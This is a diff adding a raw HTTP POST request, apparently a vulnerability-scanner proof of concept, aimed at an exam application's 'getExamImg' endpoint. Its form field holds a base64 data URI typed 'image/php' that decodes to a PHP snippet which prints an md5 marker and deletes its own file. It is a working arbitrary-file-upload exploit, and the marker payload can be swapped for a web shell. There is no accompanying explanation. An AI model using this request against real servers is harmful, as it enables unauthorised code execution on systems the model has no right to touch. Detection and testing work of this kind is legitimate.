@@ -1,0 +1,9 @@
+POST /index/Exam/getExamImg HTTP/1.1
+Host: 
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Content-Length: 95
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+
+src_data=data:image/php;base64,PD9waHAgZWNobyBtZDUoIkRWVUNlTVpHIik7dW5saW5rKF9fRklMRV9fKTs/Pg==
